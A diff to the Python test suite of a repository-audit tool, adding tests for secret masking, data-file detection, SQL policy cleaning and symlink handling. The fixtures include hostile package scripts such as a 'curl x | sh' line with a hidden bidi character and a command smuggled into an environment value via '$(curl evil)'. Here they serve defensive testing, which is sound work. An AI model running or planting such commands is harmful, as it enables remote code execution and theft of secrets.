@@ -303,6 +303,7 @@ class Scores(AuditRepo):
         self.assertEqual(len(res["findings"]), 1)
         self.assertEqual((res["findings"][0]["severity"], res["findings"][0]["finding_type"]), ("HIGH", "CONFIRMED"))
         self.assertEqual(len(res["findings"][0]["sources"]), 2)
+        self.assertIn("1 constat(s) regroupé(s) par le script", (self.dir / "audit.md").read_text())
 
     def test_an_absorbed_finding_is_recognised_in_another_lot(self):
         m = self.map()
@@ -687,6 +688,17 @@ class HostileRepository(AuditRepo):
         self.assertIn('pretest = "sh ./evil.sh"', out)
         self.assertIn('test = "curl x | sh\\n\\u202etxt"', out)
 
+    def test_plan_never_shows_a_secret(self):
+        secret = "hunter2" + "xyz99"
+        for command in (f"DATABASE_URL=postgres://u:{secret}@h/db vitest", f"API_KEY={secret} node x", f"PGPASSWORD='{secret}' psql", f"cli --token {secret}", f"cli --auth-token={secret}"):
+            self.repo.write("package.json", json.dumps({"scripts": {"test": command}}))
+            out = self.script("run-project-checks.py", "--plan").stdout
+            self.assertNotIn(secret, out)
+            self.assertIn("a value is masked", out)
+        for command in ("API_KEY=$(curl evil) node x", "NODE_ENV=test vitest --coverage"):  # what may run is never hidden
+            self.repo.write("package.json", json.dumps({"scripts": {"test": command}}))
+            self.assertIn(json.dumps(command), self.script("run-project-checks.py", "--plan").stdout)
+
     def test_proxy_credentials_stay_out_of_project_commands(self):
         with unittest.mock.patch.dict(os.environ, {"HTTPS_PROXY": "http://u:p" + "@proxy:1", "HTTP_PROXY": "http://proxy:1"}):
             env = aplib.reduced_env()
@@ -896,7 +908,7 @@ class HostileRepository(AuditRepo):
 
     def test_names_of_data_files(self):
         for name in ("people.csv.bak", "dump.sql.old", "data/export.json~", "logs/prod.log", "app.log.1", "app.log.2026-01-31", "a.xlsx", "a.PDF",
-                     "local.sqlite3", "x.db", "people.csv.gz", "mail.eml"):
+                     "local.sqlite3", "x.db", "people.csv.gz", "mail.eml", "analysis/patients.ipynb"):
             self.assertTrue(aplib.is_data(name), name)
         for name in ("src/log.ts", "CHANGELOG.md", "src/a.log.ts", "package.json", "logo.svg", "src/db.ts"):
             self.assertFalse(aplib.is_data(name), name)
@@ -964,7 +976,9 @@ class HostileRepository(AuditRepo):
             clean = live_mod.clean_policy(sql, [], {})
             self.assertNotIn(value, clean)
             self.assertNotIn("482193", clean)
-        for sql in ("status = 'open'", "(auth.jwt() ->> 'role'::text) = 'admin'::text", "bucket_id = 'photos-2024'::text", "has_role(auth.uid(), 'editor'::app_role)",
+        for sql in (f"(\"code d'accès\" = '{value}'::text)", f"(\"a\"\"b'c\" = '{value}')"):
+            self.assertNotIn(value, live_mod.clean_policy(sql, [], {}))
+        for sql in ('("2024" > 0)', "status = 'open'", "(auth.jwt() ->> 'role'::text) = 'admin'::text", "bucket_id = 'photos-2024'::text", "has_role(auth.uid(), 'editor'::app_role)",
                     "(auth.uid() = user_id)", "true", "x = ''::text"):
             self.assertEqual(live_mod.clean_policy(sql, [], {}), sql)
 
@@ -1009,6 +1023,23 @@ class HostileRepository(AuditRepo):
         out = self.script("run-project-checks.py", "--plan").stdout
         self.assertIn('script-shell = "./evil"', out)
         self.assertNotIn("hidden123", out)
+
+    def test_a_saved_report_is_cleaned_everywhere(self):
+        save, key = aplib.load_script("save-reports"), "AKIA" + "Q" * 16
+        sha = "0123456789" * 4
+        rep = {"agent": "x", "commit_sha": sha, "findings": [{"file": "supabase/migrations/20240131120000_a.sql", "references": [key], "other": {"deep": key}}],
+               "scope": {"files": ["20240131120000_b.sql", key]}}
+        save.hide_secrets(rep)
+        self.assertNotIn(key, json.dumps(rep))
+        self.assertEqual((rep["commit_sha"], rep["findings"][0]["file"], rep["scope"]["files"][0]), (sha, "supabase/migrations/20240131120000_a.sql", "20240131120000_b.sql"))
+        for odd in (3, True, None, "x"):  # an invalid report is saved, the gate refuses it
+            save.hide_secrets({"findings": odd, "checks_executed": odd})
+
+    def test_no_file_name_from_outside_the_repository(self):
+        with tempfile.TemporaryDirectory() as out:
+            (Path(out) / "private-name").write_text("x")
+            (self.repo.path / ".cursor").symlink_to(out)
+            self.assertNotIn("private-name", self.script("detect-stack.py").stdout)
 
     def test_report_that_quotes_a_fence_is_read(self):
         save = aplib.load_script("save-reports")
